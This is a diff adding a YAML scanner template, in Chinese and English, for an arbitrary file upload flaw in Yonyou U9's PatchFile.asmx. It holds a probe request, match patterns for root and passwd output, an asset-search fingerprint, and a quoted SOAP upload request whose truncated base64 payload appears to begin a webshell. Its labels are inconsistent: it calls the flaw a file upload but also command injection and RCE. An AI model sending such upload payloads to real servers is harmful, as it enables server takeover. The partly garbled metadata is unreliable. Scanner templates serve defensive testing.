@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-5190'
+Name: '用友U9patchfile存在任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/CS/Office/AutoUpdates/test.ashx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 6.2; WOW64) AppleWebKit/537.36 (KHTML like Gecko) Chrome/44.0.2403.155 Safari/537.36
+      Cookie: .ASPXANONYMOUS=COEq2gdm3AEkAAAANjJmNWE5MWUtMjU1ZC00NzdjLTkxNTEtNDM5OWRjOWE1Nzc20; ASP.NET_SessionId=3wzfeojwxqywily1b4t1mqk0
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友U9patchfile存在任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E用友U9 patchfile存在任意文件上传漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3E用友U9秉承互联网基因，是全球第一款基于SOA云架构的多组织企业互联网应用平台。U9以精细化管理、产业链协协同与社交化商业，帮助多组织企业（多事业部/多地点/多工厂/多法人）在互联网时代实现商业模式创新、组织变革与管理升级。用友U9 patchfile存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E用友U9%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3EHunter：web.body="logo-u9.png"%3C/li%3E
+  %3Cli%3E特征%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530282358619.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /CS/Office/AutoUpdates/PatchFile.asmx HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 6.2; WOW64)
+  Content-Length: 885
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Content-Type: text/xml; charset=utf-8
+  SOAPAction: "http://tempuri.org/SaveFile"
+  <?xml version="1.0" encoding="utf-8"?>
+   <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+   <soap:Body>
+   <SaveFile xmlns="http://tempuri.org/">
+   <binData>PCUgQCB3ZWJoYW5kbGVyIGxhbmd1YWdlPSJDIyIgY2xhc3M9IkF2ZXJhZ2VIYW5kbGVyIiAlPiAKdXNpbmcgU3lzdGVtOyA
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7623）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107623
+  https://www.yuque.com/attachments/yuque/0/2024/yaml/1622799/1709219608771-10a36555-a026-4f91-a156-474a3bc0adff.yaml?_lake_card=%7B%22src%22%3A%22https%3A%2F%2Fwww.yuque.com%2Fattachments%2Fyuque%2F0%2F2024%2Fyaml%2F1622799%2F1709219608771-10a36555-a026-4f91-a156-474a3bc0adff.yaml%22%2C%22name%22%3A%22%E7%94%A8%E5%8F%8B-u9-patchfile-%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0.yaml%22%2C%22size%22%3A1380%2C%22ext%22%3A%22yaml%22%2C%22source%22%3A%22%22%2C%22status%22%3A%22done%22%2C%22download%22%3Atrue%2C%22taskId%22%3A%22ubf164aba-5298-4de1-ab35-1a21b34a7c4%22%2C%22taskType%22%3A%22upload%22%2C%22type%22%3A%22application%2Fx-yaml%22%2C%22__spacing%22%3A%22both%22%2C%22mode%22%3A%22title%22%2C%22id%22%3A%22u26c54641%22%2C%22margin%22%3A%7B%22top%22%3Atrue%2C%22bottom%22%3Atrue%7D%2C%22card%22%3A%22file%22%7D
+  https://www.yuque.com/xiaokp7/ocvun2/uzvao9xctk2uwn5o
+  https://www.yuque.com/xiaokp7/ocvun2/uzvao9xctk2uwn5o%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U9patchfile存在任意文件上传漏洞
+    Description: |
+      【语料描述】用友U9patchfile存在任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E用友U9 patchfile存在任意文件上传漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3E用友U9秉承互联网基因，是全球第一款基于SOA云架构的多组织企业互联网应用平台。U9以精细化管理、产业链协协同与社交化商业，帮助多组织企业（多事业部/多地点/多工厂/多法人）在互联网时代实现商业模式创新、组织变革与管理升级。用友U9 patchfile存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E用友U9%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3EHunter：web.body="logo-u9.png"%3C/li%3E
+      %3Cli%3E特征%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530282358619.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /CS/Office/AutoUpdates/PatchFile.asmx HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 6.2; WOW64)
+      Content-Length: 885
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Content-Type: text/xml; charset=utf-8
+      SOAPAction: "http://tempuri.org/SaveFile"
+      <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+       <soap:Body>
+       <SaveFile xmlns="http://tempuri.org/">
+       <binData>PCUgQCB3ZWJoYW5kbGVyIGxhbmd1YWdlPSJDIyIgY2xhc3M9IkF2ZXJhZ2VIYW5kbGVyIiAlPiAKdXNpbmcgU3lzdGVtOyA
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7623）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7623)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7623). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
